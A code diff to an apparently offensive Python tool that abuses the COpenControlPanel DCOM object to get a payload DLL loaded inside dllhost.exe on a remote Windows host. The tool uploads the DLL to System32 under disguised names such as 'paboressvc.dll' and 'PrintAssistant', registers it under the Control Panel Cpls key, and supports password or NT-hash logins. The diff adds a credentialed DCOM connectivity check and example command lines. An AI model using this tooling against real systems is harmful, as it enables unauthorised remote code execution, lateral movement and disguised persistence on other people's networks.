@@ -349,6 +349,109 @@ class CPLTrigger:
         logger.info(f"[+] Registry entry created")
         return True
 
+    def dcom_test(self, timeout=5):
+        """
+        Test DCOM connectivity before doing anything else.
+        Attempts to create COpenControlPanel instance and checks for errors.
+        
+        Error codes:
+        - 0x800706ba: RPC server unavailable (firewall/DCOM disabled)
+        - 0x80070005: Access denied
+        - 0x80080005: Server execution failed
+        
+        Returns:
+            True if DCOM is working, False otherwise
+        """
+        logger.info("[*] Testing DCOM connectivity...")
+        
+        result = {'success': False, 'error': None, 'error_code': None}
+        
+        def do_test():
+            dcom = None
+            try:
+                logger.info(f"[*] Connecting to {self.target}...")
+                dcom = DCOMConnection(
+                    self.target,
+                    self.username,
+                    self.password,
+                    self.domain,
+                    self.lmhash,
+                    self.nthash,
+                    oxidResolver=True
+                )
+                logger.info("[+] DCOM connection established")
+                
+                logger.info("[*] Creating COpenControlPanel instance...")
+                iInterface = dcom.CoCreateInstanceEx(
+                    CLSID_COpenControlPanel,
+                    IID_IOpenControlPanel
+                )
+                logger.info("[+] COpenControlPanel instance created successfully")
+                
+                # Try to get the interface
+                icpanel = IOpenControlPanel(iInterface)
+                logger.info("[+] IOpenControlPanel interface obtained")
+                
+                result['success'] = True
+                
+            except Exception as e:
+                error_str = str(e)
+                result['error'] = error_str
+                
+                # Parse error code
+                if '0x800706ba' in error_str.lower():
+                    result['error_code'] = '0x800706ba'
+                    logger.error("[-] Error 0x800706BA: RPC server unavailable")
+                    logger.error("    Possible causes:")
+                    logger.error("    - Windows Firewall blocking DCOM/RPC ports")
+                    logger.error("    - DCOM is disabled on target")
+                    logger.error("    - Target is unreachable on dynamic RPC ports")
+                elif '0x80070005' in error_str.lower():
+                    result['error_code'] = '0x80070005'
+                    logger.error("[-] Error 0x80070005: Access denied")
+                    logger.error("    Possible causes:")
+                    logger.error("    - Insufficient privileges")
+                    logger.error("    - DCOM permissions not configured")
+                elif '0x80080005' in error_str.lower():
+                    result['error_code'] = '0x80080005'
+                    logger.error("[-] Error 0x80080005: Server execution failed")
+                    logger.error("    Possible causes:")
+                    logger.error("    - COM object not registered")
+                    logger.error("    - Server-side COM error")
+                else:
+                    logger.error(f"[-] DCOM Error: {error_str[:100]}...")
+                    
+            finally:
+                if dcom:
+                    try:
+                        dcom.disconnect()
+                    except:
+                        pass
+        
+        thread = threading.Thread(target=do_test)
+        thread.daemon = True
+        thread.start()
+        thread.join(timeout=timeout)
+        
+        if thread.is_alive():
+            logger.error(f"[-] DCOM test timed out after {timeout}s")
+            logger.error("    This usually indicates firewall blocking or network issues")
+            return False
+        
+        if result['success']:
+            logger.info("[+] ========================================")
+            logger.info("[+] DCOM TEST PASSED!")
+            logger.info("[+] ========================================")
+            logger.info("[+] COpenControlPanel DCOM object is accessible")
+            logger.info("[+] You can proceed with execution")
+            return True
+        else:
+            logger.error("[-] ========================================")
+            logger.error("[-] DCOM TEST FAILED!")
+            logger.error("[-] ========================================")
+            logger.error("[-] Check firewall settings and DCOM configuration")
+            return False
+
     def trigger(self, cpl_name='x', timeout=5):
         """
         Trigger CPL loading via DCOM IOpenControlPanel::Open()
@@ -599,7 +702,7 @@ def main():
 ║                                                                    ║
 ║  Technique: COpenControlPanel DCOM Object Abuse                    ║
 ║  Process:   DLL loads in dllhost.exe (COM Surrogate)               ║
-║  Registry:  HKCU or HKLM\\...\\Control Panel\\Cpls                 ║
+║  Registry:  HKCU or HKLM\\...\\Control Panel\\Cpls                   ║
 ║                                                                    ║
 ║  Default DLL names:                                                ║
 ║    HKCU: paboressvc.dll   (Registry: PrintAssistant)               ║
@@ -615,6 +718,9 @@ def main():
         formatter_class=argparse.RawDescriptionHelpFormatter,
         epilog='''
 Examples:
+  # Test DCOM connectivity first (recommended before execution)
+  %(prog)s -i 192.168.1.10 -d DOMAIN -u admin -p 'password' --dcom-test
+  
   # Basic execution (HKCU, default names, uploads to System32)
   %(prog)s -i 192.168.1.10 -d DOMAIN -u admin -p 'password' -f payload.dll
   
@@ -671,6 +777,8 @@ Examples:
                                help='Run init trigger first (for first-time setup)')
     options_group.add_argument('--trigger-only', action='store_true',
                                help='Only trigger (skip upload/register)')
+    options_group.add_argument('--dcom-test', action='store_true',
+                               help='Test DCOM connectivity before execution')
     options_group.add_argument('--timeout', type=int, default=5,
                                help='DCOM call timeout in seconds (default: 5)')
     
@@ -700,8 +808,8 @@ Examples:
         sys.exit(1)
 
     # Validate arguments based on mode
-    if not args.trigger_only and not args.cleanup_only and not args.file:
-        logger.error("[-] Must specify -f/--file, --trigger-only, or --cleanup-only")
+    if not args.trigger_only and not args.cleanup_only and not args.dcom_test and not args.file:
+        logger.error("[-] Must specify -f/--file, --trigger-only, --cleanup-only, or --dcom-test")
         sys.exit(1)
 
     # Create trigger instance
@@ -716,7 +824,11 @@ Examples:
     success = False
     
     try:
-        if args.cleanup_only:
+        if args.dcom_test:
+            # DCOM test only
+            success = trigger.dcom_test(timeout=args.timeout)
+            
+        elif args.cleanup_only:
             # Cleanup only mode
             do_reg = not args.cleanup_file  # If only file specified, skip registry
             do_file = not args.cleanup_registry  # If only registry specified, skip file
